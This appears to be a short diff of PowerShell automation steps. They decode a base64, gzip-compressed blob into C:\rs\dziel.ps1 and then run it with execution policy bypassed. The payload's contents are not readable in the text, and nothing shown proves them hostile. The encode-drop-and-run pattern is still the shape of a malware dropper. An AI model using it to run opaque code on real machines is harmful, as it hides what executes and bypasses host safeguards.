@@ -1,0 +1,8 @@
+bez-zrzutu
+ps <<XX
+New-Item -ItemType Directory -Force (Split-Path 'C:\rs\dziel.ps1') | Out-Null
+$m=New-Object IO.MemoryStream(,[Convert]::FromBase64String('H4sICG2bOGsCA2R6aWVsLnBzMQBtUd1rwjAQf/evOEogLbTdw2APFR9EJwpDRQUHc2xZe7WBmHTJiTrZ/774Md3YyEvu7pffx4XVLd7JFtYtig+JKqUt8SY8DUZpTyp8zrK5lYRtpWa4pZDVMRdvOY8apbEo8ipkrhIWQWrgQ6ORx3yCouDRvgHsvTUlYSkZW5Ojc1CbDVpXoVKQtO1yvUJND9IR8GRoPKj0ip4g6ZjVSuiCx8Erc60fXkY16pCz2oMO12+xmJ9c8KgJJ8WpQqzhLoBkLJybVXYNyVzqwmymtFMIfVkUqH+jbxtwCSWOgc7kxw34RNfxSmq8II7jGLqokH7kB7I72AMr/wQ4LPFkn4n4yOV9szLtSlcbh6GvgvNaM2Di5iRnaOO9YgCfkAvKK8/9D4qF7CW93+ZYkzQ6HWiN9lr2J+jWitKZmZKVehnyRx5FB0p/Dh+WzoWknvFPJIWR730B3jI1Lx8CAAA=')); $g=New-Object IO.Compression.GZipStream($m,[IO.Compression.CompressionMode]::Decompress); $f=[IO.File]::Create('C:\rs\dziel.ps1'); $g.CopyTo($f); $f.Close(); (Get-Item 'C:\rs\dziel.ps1').Length
+XX
+ps <<XX
+powershell -NoProfile -ExecutionPolicy Bypass -File C:\rs\dziel.ps1 2>&1 | Out-String -Width 200
+XX
